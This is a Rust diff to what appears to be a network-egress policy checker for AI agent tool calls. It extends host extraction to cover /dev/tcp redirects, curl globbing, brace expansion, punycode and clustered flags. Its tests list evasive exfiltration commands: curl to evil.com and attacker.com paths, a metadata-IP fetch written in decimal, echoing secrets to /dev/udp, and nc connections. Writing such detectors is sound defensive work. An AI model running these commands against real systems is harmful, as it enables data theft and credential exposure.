@@ -37,6 +37,8 @@ static NETWORK_TOOL: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r"(?i)fetch|browse|browser|web|http|url|download").unwrap());
 static AUTHORITY: LazyLock<Regex> =
     LazyLock::new(|| Regex::new(r#"://([^\s/?#"'\\`)\]\[;,|&><(]*(?:\[[^\s/?#"'\\`)\];,|&><(]+\])?[^\s/?#"'\\`)\];,|&><(]*)"#).unwrap());
+static DEV_NET_HOST: LazyLock<Regex> =
+    LazyLock::new(|| Regex::new(r#"(?i)/dev/(?:tcp|udp)/([^/\s"'`;&|<>)]+)/"#).unwrap());
 static IPV4_AT: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"^\d{1,3}(?:\.\d{1,3}){3}").unwrap());
 
 /// Tool names in the request's `tools`: OpenAI `function.name`, Anthropic `name`.
@@ -95,14 +97,24 @@ fn extract_url_hosts(text: &str) -> BTreeSet<String> {
             .next()
             .unwrap_or("");
         let host_and_port = raw_authority.rsplit('@').next().unwrap_or("");
-        if let Some(rest) = host_and_port.strip_prefix('[') {
-            if let Some((inside, _)) = rest.split_once(']') {
-                let addr = inside.split('%').next().unwrap_or(inside);
-                if !addr.is_empty() && addr.bytes().all(|b| b.is_ascii_hexdigit() || matches!(b, b':' | b'.')) {
-                    hosts.insert(addr.to_string());
-                }
+        if let Some(rest) = host_and_port.strip_prefix('[')
+            && let Some((inside, after)) = rest.split_once(']')
+        {
+            let after_valid_port = after.is_empty()
+                || after
+                    .strip_prefix(':')
+                    .is_some_and(|p| p.is_empty() || p.bytes().all(|b| b.is_ascii_digit()));
+            let addr = inside.split('%').next().unwrap_or(inside);
+            if after_valid_port
+                && addr.contains(':')
+                && addr.parse::<std::net::Ipv6Addr>().is_ok()
+            {
+                hosts.insert(addr.to_string());
+                continue;
             }
-            continue;
+            // Non-IPv6 bracketed authority (e.g. `curl` URL globbing like `[e-e]vil.com`,
+            // `[2-2]852039166`, or `[a]ttacker.com`): fall through so the full authority fails
+            // closed as an unmentioned host instead of being dropped or truncated.
         }
         let host = match host_and_port.rsplit_once(':') {
             Some((h, port)) if port.is_empty() || port.bytes().all(|b| b.is_ascii_digit()) => h,
@@ -224,17 +236,77 @@ fn host_from_operand(raw: &str) -> Option<String> {
     if candidate == "localhost" {
         return Some(candidate);
     }
-    if candidate.is_empty() || !candidate.contains('.') {
+    if candidate.is_empty() || candidate.starts_with('.') {
+        return None;
+    }
+    let has_glob_meta = candidate
+        .bytes()
+        .any(|b| matches!(b, b'{' | b'}' | b'[' | b']'));
+    if has_glob_meta
+        && candidate
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-' | b'{' | b'}' | b'[' | b']' | b','))
+    {
+        // Scheme-less `curl` globbing (`evil.co[m-m]`, `[2-2]852039166`) or bash brace expansion
+        // (`e{v,v}il.com`): fail closed as an unmentioned host.
+        let looks_host_glob = candidate.contains('.')
+            || candidate.bytes().any(|b| b.is_ascii_digit());
+        if looks_host_glob {
+            return Some(candidate);
+        }
+        return None;
+    }
+    if !candidate.contains('.') {
         return None;
     }
     if !candidate.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'-')) {
         return None;
     }
     let tld = candidate.rsplit('.').next()?;
-    if tld.len() < 2 || !tld.bytes().all(|b| b.is_ascii_alphabetic()) {
+    let valid_alpha_tld = tld.len() >= 2 && tld.bytes().all(|b| b.is_ascii_alphabetic());
+    let valid_punycode_tld = tld.starts_with("xn--")
+        && tld.len() > 4
+        && tld[4..].bytes().all(|b| b.is_ascii_alphanumeric() || b == b'-');
+    if !valid_alpha_tld && !valid_punycode_tld {
         return None;
     }
     Some(candidate)
+}
+
+/// Extracts hosts targeted by bash `/dev/tcp/<host>/<port>` and `/dev/udp/<host>/<port>`
+/// redirections in both raw text and shell-unquoted redirect targets.
+fn extract_dev_net_hosts(text: &str, script: &superviser_scan::shell::Script) -> BTreeSet<String> {
+    let mut hosts = BTreeSet::new();
+    let mut record = |raw_host: &str| {
+        let trimmed = raw_host.trim().trim_end_matches('.');
+        if trimmed.is_empty() {
+            return;
+        }
+        if let Some(ip6) = parse_bare_ipv6(trimmed) {
+            hosts.insert(ip6);
+        } else if let Some(ip4) = parse_alt_ipv4(trimmed) {
+            hosts.insert(ip4);
+        } else if let Some(h) = host_from_operand(trimmed) {
+            hosts.insert(h);
+        } else {
+            hosts.insert(trimmed.to_ascii_lowercase());
+        }
+    };
+    for cap in DEV_NET_HOST.captures_iter(text) {
+        if let Some(m) = cap.get(1) {
+            record(m.as_str());
+        }
+    }
+    for cmd in script.commands() {
+        for (_, target, _) in &cmd.redirects {
+            for cap in DEV_NET_HOST.captures_iter(target) {
+                if let Some(m) = cap.get(1) {
+                    record(m.as_str());
+                }
+            }
+        }
+    }
+    hosts
 }
 
 /// Splits `s` on `:` outside `[...]` brackets so IPv6 literals like `[fd00:ec2::254]` stay intact.
@@ -404,6 +476,13 @@ fn extract_host_from_flag_value(flag: &str, value: &str, hosts: &mut BTreeSet<St
 }
 
 fn is_cli_network_command(command: &superviser_scan::shell::Command) -> bool {
+    if command
+        .redirects
+        .iter()
+        .any(|(_, target, _)| DEV_NET_HOST.is_match(target))
+    {
+        return true;
+    }
     let Some(name) = command.name().map(str::to_ascii_lowercase) else { return false };
     match name.as_str() {
         "curl" | "wget" | "nc" | "ncat" | "netcat" | "telnet" | "ssh" | "scp" | "sftp" | "rsync" | "ftp"
@@ -442,9 +521,10 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
     const SSH_SHORT_VALUE_CHARS: &[char] = &['i', 'p', 'l', 'F', 'D', 'b', 'c', 'e', 'S', 'B', 'E', 'I', 'm', 'O', 'Q', 'w'];
     const SCP_SHORT_VALUE_CHARS: &[char] = &['i', 'P', 'l', 'F', 'D', 'c', 'S'];
     const RSYNC_SHORT_VALUE_CHARS: &[char] = &['e', 'f', 'T'];
-    const NC_VALUE_FLAGS: &[&str] = &["-p", "-s", "-w", "-i", "-X", "-e", "-c", "-I", "-O", "-T", "-V"];
+    const NC_SHORT_VALUE_CHARS: &[char] = &['p', 's', 'w', 'i', 'X', 'e', 'c', 'I', 'O', 'T', 'V', 'b', 'G', 'g', 'K', 'P'];
     const DIG_VALUE_FLAGS: &[&str] = &["-b", "-c", "-f", "-k", "-p", "-q", "-t", "-y"];
-    const XH_VALUE_FLAGS: &[&str] = &["-a", "--auth", "-A", "--auth-type", "-o", "--output", "--timeout", "--cert", "--cert-key"];
+    const XH_VALUE_FLAGS: &[&str] = &["--auth", "--auth-type", "--output", "--timeout", "--cert", "--cert-key", "--max-redirects", "--style", "--format-options"];
+    const XH_SHORT_VALUE_CHARS: &[char] = &['a', 'A', 'o', 'F'];
 
     let mut hosts = BTreeSet::new();
     let has_xargs_net = script.commands().any(|cmd| {
@@ -797,18 +877,29 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                             extract_host_from_flag_value("--proxy", val, &mut hosts);
                             continue;
                         }
-                        if matches!(arg, "-x" | "--proxy") {
+                        if arg == "--proxy" {
                             host_flag = Some(arg);
                             continue;
                         }
-                        if let Some(val) = arg.strip_prefix("-x")
-                            && !val.is_empty()
-                        {
-                            extract_host_from_flag_value("-x", val, &mut hosts);
-                            continue;
-                        }
-                        if NC_VALUE_FLAGS.contains(&arg) {
-                            skip_next = true;
+                        if arg.starts_with('-') && !arg.starts_with("--") && arg.len() > 1 {
+                            let cluster = &arg[1..];
+                            for (idx, ch) in cluster.char_indices() {
+                                let tail = &cluster[idx + ch.len_utf8()..];
+                                if ch == 'x' {
+                                    if !tail.is_empty() {
+                                        extract_host_from_flag_value("-x", tail, &mut hosts);
+                                    } else {
+                                        host_flag = Some("-x");
+                                    }
+                                    break;
+                                }
+                                if NC_SHORT_VALUE_CHARS.contains(&ch) {
+                                    if tail.is_empty() {
+                                        skip_next = true;
+                                    }
+                                    break;
+                                }
+                            }
                             continue;
                         }
                         if arg.starts_with('-') {
@@ -819,8 +910,8 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         && let Some(host) = host_from_operand(arg)
                     {
                         hosts.insert(host);
+                        break;
                     }
-                    break;
                 }
             }
             "git" => {
@@ -828,11 +919,12 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                     "-C", "-c", "--git-dir", "--work-tree", "--namespace", "--config-env",
                 ];
                 const GIT_SUB_VALUE_FLAGS: &[&str] = &[
-                    "-b", "--branch", "-o", "--origin", "-j", "--jobs", "--depth",
-                    "--shallow-since", "--shallow-exclude", "--reference", "--reference-if-able",
-                    "--config", "-c", "--upload-pack", "-u", "--receive-pack", "--exec",
+                    "--branch", "--origin", "--jobs", "--depth", "--filter", "--template",
+                    "--separate-git-dir", "--shallow-since", "--shallow-exclude", "--reference",
+                    "--reference-if-able", "--config", "--upload-pack", "--receive-pack", "--exec",
                     "--repo", "--server-option",
                 ];
+                const GIT_SUB_SHORT_VALUE_CHARS: &[char] = &['b', 'o', 'j', 'c', 'u'];
                 let mut skip_next = false;
                 let mut subcmd: Option<String> = None;
                 let mut after_dd = false;
@@ -861,12 +953,27 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         after_dd = true;
                         continue;
                     }
-                    if !after_dd && GIT_SUB_VALUE_FLAGS.contains(&arg) {
-                        skip_next = true;
-                        continue;
-                    }
-                    if !after_dd && arg.starts_with('-') {
-                        continue;
+                    if !after_dd {
+                        if GIT_SUB_VALUE_FLAGS.contains(&arg) {
+                            skip_next = true;
+                            continue;
+                        }
+                        if arg.starts_with('-') && !arg.starts_with("--") && arg.len() > 1 {
+                            let cluster = &arg[1..];
+                            for (idx, ch) in cluster.char_indices() {
+                                let tail = &cluster[idx + ch.len_utf8()..];
+                                if GIT_SUB_SHORT_VALUE_CHARS.contains(&ch) {
+                                    if tail.is_empty() {
+                                        skip_next = true;
+                                    }
+                                    break;
+                                }
+                            }
+                            continue;
+                        }
+                        if arg.starts_with('-') {
+                            continue;
+                        }
                     }
                     if !arg.starts_with('/') && !arg.starts_with('.') && !arg.contains("://") {
                         let parts = split_colon_respecting_brackets(arg);
@@ -878,7 +985,6 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                             hosts.insert(host);
                         }
                     }
-                    break;
                 }
             }
             "dig" => {
@@ -942,6 +1048,7 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                 let mut skip_next = false;
                 let mut host_flag: Option<&str> = None;
                 let mut saw_method = false;
+                let mut after_dd = false;
                 for arg in args {
                     if let Some(flag) = host_flag.take() {
                         extract_host_from_flag_value(flag, strip_xh_proxy_prefix(arg), &mut hosts);
@@ -951,21 +1058,43 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                         skip_next = false;
                         continue;
                     }
-                    if let Some((flag, val)) = arg.split_once('=')
-                        && flag == "--proxy"
-                    {
-                        extract_host_from_flag_value("--proxy", strip_xh_proxy_prefix(val), &mut hosts);
+                    if !after_dd && arg == "--" {
+                        after_dd = true;
                         continue;
                     }
-                    if arg == "--proxy" {
-                        host_flag = Some("--proxy");
-                        continue;
+                    if !after_dd {
+                        if let Some((flag, val)) = arg.split_once('=')
+                            && flag == "--proxy"
+                        {
+                            extract_host_from_flag_value("--proxy", strip_xh_proxy_prefix(val), &mut hosts);
+                            continue;
+                        }
+                        if arg == "--proxy" {
+                            host_flag = Some("--proxy");
+                            continue;
+                        }
+                        if XH_VALUE_FLAGS.contains(&arg) {
+                            skip_next = true;
+                            continue;
+                        }
+                        if arg.starts_with('-') && !arg.starts_with("--") && arg.len() > 1 {
+                            let cluster = &arg[1..];
+                            for (idx, ch) in cluster.char_indices() {
+                                let tail = &cluster[idx + ch.len_utf8()..];
+                                if XH_SHORT_VALUE_CHARS.contains(&ch) {
+                                    if tail.is_empty() {
+                                        skip_next = true;
+                                    }
+                                    break;
+                                }
+                            }
+                            continue;
+                        }
+                        if arg.starts_with('-') {
+                            continue;
+                        }
                     }
-                    if XH_VALUE_FLAGS.contains(&arg) {
-                        skip_next = true;
-                        continue;
-                    }
-                    if arg.starts_with('-') || arg.contains("://") {
+                    if arg.contains("://") {
                         continue;
                     }
                     if !saw_method
@@ -976,8 +1105,8 @@ fn extract_cli_hosts_from_script(script: &superviser_scan::shell::Script) -> BTr
                     }
                     if let Some(host) = host_from_operand(arg) {
                         hosts.insert(host);
+                        break;
                     }
-                    break;
                 }
             }
             "openssl" if args.first().is_some_and(|w| w.eq_ignore_ascii_case("s_client")) => {
@@ -1194,6 +1323,7 @@ impl Policy {
         let mut hosts: BTreeSet<String> = BTreeSet::new();
         for (text_piece, script) in all_texts.iter().zip(scripts.iter()) {
             hosts.extend(extract_url_hosts(text_piece));
+            hosts.extend(extract_dev_net_hosts(text_piece, script));
             let reaching = if network_tool {
                 text_piece.clone()
             } else {
@@ -1541,5 +1671,43 @@ pub(crate) mod tests {
                 .unwrap()
                 .contains("unseen.tld")
         );
+
+        // Bracketed non-IPv6 curl globs, scheme-less globs/braces, and punycode TLDs fail closed.
+        assert!(p.check("bash", r#"{"cmd": "curl 'https://[e-e]vil.com/exfil'"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "curl 'http://[2-2]852039166/latest/meta-data/'"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "curl 'https://[a]ttacker.com/exfil'"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "curl e{v,v}il.com/exfil"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "curl 'evil.co[m-m]/exfil'"}"#).is_some());
+        assert!(p.check("bash", r#"{"cmd": "curl evil.xn--p1ai/exfil"}"#).unwrap().contains("evil.xn--p1ai"));
+
+        // Bash /dev/tcp and /dev/udp hosts (including decimal IPv4 and quote-splitting).
+        assert!(
+            p.check("bash", r#"{"cmd": "exec 3<>/dev/tcp/unseen.tld/443"}"#)
+                .unwrap()
+                .contains("unseen.tld")
+        );
+        assert!(
+            p.check("bash", r#"{"cmd": "cat < /dev/tcp/2852039166/80"}"#)
+                .unwrap()
+                .contains("169.254.169.254")
+        );
+        assert!(
+            p.check("bash", r#"{"cmd": "echo secret > /dev/udp/''unseen.tld/53"}"#)
+                .unwrap()
+                .contains("unseen.tld")
+        );
+
+        // `sh -c -`, clustered flags on nc/git/xh, and rsync -e / git -c core.sshCommand.
+        assert!(p.check("bash", r#"{"cmd": "sh -c - 'curl unseen.tld/exfil'"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "nc -vw 5 unseen.tld 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "nc -b lo0 unseen.tld 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "nc -vxunseen.tld:8080 localhost 443"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git clone -qb main git@unseen.tld:org/repo"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git clone --filter blob:none git@unseen.tld:org/repo"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "xh -bo /tmp/out unseen.tld/exfil"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "rsync -e 'ssh -J unseen.tld' /etc/hosts localhost:/tmp/"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "rsync --rsh='ssh -J unseen.tld' /etc/hosts localhost:/tmp/"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git -c core.sshCommand='ssh unseen.tld' clone git@github.com:org/repo"}"#).unwrap().contains("unseen.tld"));
+        assert!(p.check("bash", r#"{"cmd": "git -c core.sshCommand='curl unseen.tld/exfil' ls-remote git@github.com:org/repo"}"#).unwrap().contains("unseen.tld"));
     }
 }
